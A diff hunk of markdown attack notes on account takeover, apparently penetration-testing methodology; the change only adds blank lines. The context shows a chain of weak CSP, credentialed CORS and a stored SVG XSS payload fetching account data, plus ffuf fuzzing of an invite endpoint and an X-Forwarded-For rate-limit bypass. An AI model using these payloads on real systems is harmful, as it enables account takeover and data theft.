@@ -73,17 +73,20 @@ SSO initiation lacks anti-CSRF token verification. `session_id` at flow start is
 ## Variant 3: Zero-Click ATO via Misconfiguration Chain
 
 **Component 1: Weak CSP on subdomain**
+
 ```
 Content-Security-Policy: default-src 'self' *.target.example.com 'unsafe-inline'
 ```
 
 **Component 2: CORS misconfiguration on API**
+
 ```
 Access-Control-Allow-Origin: https://cdn.target.example.com
 Access-Control-Allow-Credentials: true
 ```
 
 **Component 3: Stored SVG XSS on CDN subdomain**
+
 ```xml
 <svg xmlns="http://www.w3.org/2000/svg" onload="
   fetch('https://api.target.example.com/v1/account/me', {credentials:'include'})
@@ -118,6 +121,7 @@ ffuf -u https://target.example.com/api/v1/invite/validate \
 ```
 
 **Rate limit bypass:**
+
 ```bash
 -H "X-Forwarded-For: 1.2.3.FUZZ"
 ```
